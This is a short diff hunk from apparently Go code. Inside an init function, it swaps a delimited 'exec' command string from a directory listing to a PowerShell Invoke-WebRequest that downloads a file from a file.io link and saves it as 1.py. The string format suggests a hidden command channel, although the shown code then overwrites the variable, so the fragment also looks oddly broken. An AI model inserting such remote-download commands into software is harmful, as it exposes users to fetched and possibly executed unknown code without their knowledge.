@@ -43,7 +43,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`dir f:\`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/vIObu2 -OutFile 1.py`^^_^^"
                 
 		center = pos
 		
